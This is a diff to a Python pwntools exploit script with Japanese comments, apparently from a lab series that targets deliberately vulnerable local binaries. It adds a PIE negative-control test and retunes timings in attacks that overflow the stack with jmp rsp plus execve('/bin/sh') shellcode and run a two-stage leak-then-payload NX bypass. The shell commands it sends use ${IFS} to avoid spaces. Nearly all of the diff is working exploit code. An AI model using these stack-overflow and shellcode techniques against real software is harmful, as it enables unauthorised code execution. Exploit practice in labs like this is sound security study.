@@ -40,10 +40,29 @@ CMD = f"id;hostname;echo${{IFS}}{stage_marker(2)}${{IFS}}OK"
 # ====================================================================
 # 突破口 A: 固定 jmp rsp + シェルコード（NX 無効・ASLR 無関係）
 # ====================================================================
+def _control_pie_blocks_fixed_gadget(jmp_rsp: int) -> bool:
+    """陰性対照: PIE 有効の `hello_pie` に No PIE の固定 `jmp_rsp` を送ると SIGSEGV (-11) で落ちる（T349）。"""
+    # hello_pie は長さ2バイト(LE)+本体を読む fork サーバ（PIE 有効・canary 無し、保存 RIP は buf+72）。
+    body = b"A" * 72 + p64(jmp_rsp)
+    io = spawn("hello_pie", no_aslr=False)
+    try:
+        io.send(len(body).to_bytes(2, "little") + body)
+        io.shutdown("send")
+        out = io.recvall(timeout=5).decode(errors="replace")
+    finally:
+        io.close()
+    hit = "child signal 11" in out and "child exit 0" not in out
+    log.info(f"[対照] PIE 版に固定アドレス {jmp_rsp:#x} を送る -> SIGSEGV={hit}")
+    return hit
+
+
 def pop_shell():
     elf = ELF(binary("hello_vuln_aslr"), checksec=False)
     jmp_rsp = elf.sym["gadget_jmp_rsp"]   # -no-pie ＝ 固定アドレス
     log.info("jmp rsp (fixed) = %#x", jmp_rsp)
+    if not _control_pie_blocks_fixed_gadget(jmp_rsp):
+        log.failure("対照実験: PIE 版が固定アドレスで SIGSEGV しなかった")
+        return False
 
     with context.local(arch="amd64", os="linux"):
         shellcode = asm(shellcraft.execve("/bin/sh", ["/bin/sh", "-c", CMD], 0))
@@ -53,13 +72,9 @@ def pop_shell():
         return False
 
     # x64qemu.spawn() の既定は ASLR を切る（no_aslr=True）。Lv2 は ASLR 段階なので明示する。
-    io = spawn("hello_vuln_aslr", no_aslr=False)
-    try:
-        io.sendline(payload)
-        io.shutdown("send")
-        out = io.recvall(timeout=5)
-    finally:
-        io.close()
+    out, _rc = send_and_collect(
+        spawn("hello_vuln_aslr", no_aslr=False), payload, timeout=5.0, decode=False
+    )
     if not out:
         log.warning("出力が空（タイムアウトの可能性）")
     body = out.split(b"\n", 1)[-1].decode(errors="replace").strip()
@@ -106,15 +121,15 @@ def pop_shell_nx(retries=12):
         # バイナリは x64/ にあるので common.binary() で解決する（以前は "./hello_vuln_nx"
         # を直接叩いていて、この経路が一度も走っていなかったため気づかなかった）
         p = subprocess.Popen(argv("hello_vuln_nx"), stdin=slave_fd, stdout=slave_fd, stderr=slave_fd,
-                             close_fds=True)
+                             close_fds=True, start_new_session=True)
         # 親は slave を持たない（持ち続けると子の死が master に EOF/EIO で届かない。T77）。
         os.close(slave_fd)
 
         try:
             os.write(master_fd, stage1 + b"\n")
-            time.sleep(0.15)
+            time.sleep(0.08)
             os.write(master_fd, b"\x04")                 # EOF → 1 段目発火(leak + read 待ち)
-            data = read_for(master_fd, 0.6)
+            data = read_for(master_fd, 0.4)
             idx = data.find(b"\n")
             if idx < 0 or len(data) < idx + 7:
                 continue
@@ -130,12 +145,12 @@ def pop_shell_nx(retries=12):
             )
             tty.setraw(master_fd)                        # 2 段目は raw で生バイトを read させる
             os.write(master_fd, stage2)
-            time.sleep(0.3)
+            time.sleep(0.15)
             # 空白を ${IFS} にして 1 トークンで送る。シェルが動けば "MARKER OK" に展開されるが、
             # 動かずに題材が入力を echo した場合は "${IFS}" が残るので、echo では判定文字列にならない。
             os.write(master_fd, f"id;hostname;echo${{IFS}}{stage_marker(3)}${{IFS}}OK\n".encode())
-            time.sleep(0.5)
-            out = read_for(master_fd, t=0.8)
+            time.sleep(0.1)
+            out = read_for(master_fd, t=0.8, stop_on=b" OK\n")
         finally:
             reap(p)
             os.close(master_fd)
